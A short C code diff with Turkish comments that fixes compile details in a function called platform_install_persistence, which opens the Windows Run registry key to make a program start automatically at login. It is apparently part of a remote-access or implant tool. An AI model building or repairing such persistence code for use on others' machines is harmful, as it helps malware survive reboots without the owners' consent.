@@ -9,7 +9,8 @@
 #include <stdlib.h>
 #include <unistd.h>
 #include <string.h>  
-#include <errno.h>  
+#include <errno.h>
+
 
 
 
@@ -91,6 +92,7 @@ void platform_sleep_ms(unsigned int milliseconds)
    
 int platform_install_persistence(void){
   #ifdef _WIN32
+  #include <windows.h>
 
   /* Windows Kalıcılık: Registry (Kayıt Defteri) yöntemi */
   char path[MAX_PATH];
@@ -102,7 +104,7 @@ int platform_install_persistence(void){
   }
   // 2. Windows'un başlangıç (Run) anahtarını aç
   const char *run_key = "Software\\Microsoft\\Windows\\CurrentVersion\\Run";
-  if(RegOpenKeyExA(HKEY_CURRENT_USER, run_key, 0,KEY_SET_VALUE, &hkey) != ERROR_SUCCESS){
+  if(RegOpenKeyExA(HKEY_CURRENT_USER, run_key, 0,KEY_SET_VALUE, &hKey) != ERROR_SUCCESS){
     return -1;
   }
 
